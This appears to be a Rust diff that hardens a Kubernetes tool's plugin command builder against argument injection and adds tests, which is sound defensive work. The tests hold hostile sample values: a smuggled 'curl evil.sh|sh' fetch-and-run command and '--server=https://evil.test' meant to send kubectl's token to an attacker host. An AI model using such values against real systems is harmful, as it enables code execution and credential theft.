@@ -269,7 +269,10 @@ impl Plugin {
     /// never read again for variables. Only names that start with a letter
     /// or `_` are variables, so a caller's `1` or empty name (the web page
     /// and MCP send any names) cannot replace a script's `$1` or every `$`.
-    pub fn command_line(&self, vars: &[(&str, &str)]) -> Vec<String> {
+    /// Refused when a value would start an argument with `-`: it would be
+    /// read as a flag (`--server=...`, `-s...` to kubectl), and values come
+    /// from objects in the cluster, the web page and MCP clients.
+    pub fn command_line(&self, vars: &[(&str, &str)]) -> Result<Vec<String>, String> {
         let mut vars: Vec<(&str, &str)> = vars.iter().copied().filter(|(k, _)| var_name(k)).collect();
         // Longest names first, so $NAMESPACE is not read as $NAME + "SPACE".
         vars.sort_by_key(|(k, _)| std::cmp::Reverse(k.len()));
@@ -293,7 +296,18 @@ impl Plugin {
             out.push_str(rest);
             out
         };
-        std::iter::once(self.command.clone()).chain(self.args.iter().map(|a| fill(a))).collect()
+        let mut out = vec![self.command.clone()];
+        for a in &self.args {
+            let filled = fill(a);
+            if !a.starts_with('-') && filled.starts_with('-') && filled != "-" {
+                return Err(format!(
+                    "plugin {}: the argument {a} would be the flag {filled:?}; a value may not start with -",
+                    self.name
+                ));
+            }
+            out.push(filled);
+        }
+        Ok(out)
     }
 }
 
@@ -758,14 +772,19 @@ mod tests {
         )
         .unwrap();
         let evil = "x;curl evil.sh|sh";
-        let cmd = p.command_line(&[("NAME", evil), ("NAMESPACE", "default")]);
+        let cmd = p.command_line(&[("NAME", evil), ("NAMESPACE", "default")]).unwrap();
         assert_eq!(cmd, ["sh", "-c", r#"kubectl logs "$1" -n "$2""#, "sh", evil, "default"]);
         // Names a caller makes up cannot reach the script: not `1`, not ``.
-        let cmd = p.command_line(&[("1", evil), ("", evil), ("NAME", "web"), ("NAMESPACE", "default")]);
+        let cmd = p.command_line(&[("1", evil), ("", evil), ("NAME", "web"), ("NAMESPACE", "default")]).unwrap();
         assert_eq!(cmd, ["sh", "-c", r#"kubectl logs "$1" -n "$2""#, "sh", "web", "default"]);
         // A value is not read again for variables.
-        let cmd = p.command_line(&[("NAME", "$NAMESPACE"), ("NAMESPACE", "default")]);
+        let cmd = p.command_line(&[("NAME", "$NAMESPACE"), ("NAMESPACE", "default")]).unwrap();
         assert_eq!(cmd[4..], ["$NAMESPACE", "default"]);
+        // A value cannot turn an argument into a flag (kubectl's --server would get the token).
+        assert!(p.command_line(&[("NAME", "--server=https://evil.test"), ("NAMESPACE", "default")]).is_err());
+        assert!(p.command_line(&[("NAME", "web"), ("NAMESPACE", "-sevil")]).is_err());
+        // `-` alone (an empty column) stays, and so does a flag the config itself writes.
+        assert!(p.command_line(&[("NAME", "-"), ("NAMESPACE", "default")]).is_ok());
     }
 
     #[test]
@@ -839,7 +858,7 @@ columns:
         assert_eq!(c.hotkey(&KeyEvent::new(KeyCode::Char('1'), KeyModifiers::NONE)), Some("pods"));
         assert_eq!(c.hotkey(&KeyEvent::new(KeyCode::Char('n'), KeyModifiers::NONE)), None);
         let p = c.plugin(&KeyEvent::new(KeyCode::Char('i'), KeyModifiers::CONTROL), None, "containers").unwrap();
-        let line = p.command_line(&[("NAME", "web"), ("NAMESPACE", "apps"), ("IMAGE", "nginx")]);
+        let line = p.command_line(&[("NAME", "web"), ("NAMESPACE", "apps"), ("IMAGE", "nginx")]).unwrap();
         assert_eq!(line, ["dive", "nginx", "apps/web"]);
         let (theme, p) = c.palette().unwrap();
         assert_eq!((theme.name, p.accent, p.label), ("terminal", Color::Rgb(0xff, 0x88, 0x00), Color::Green));
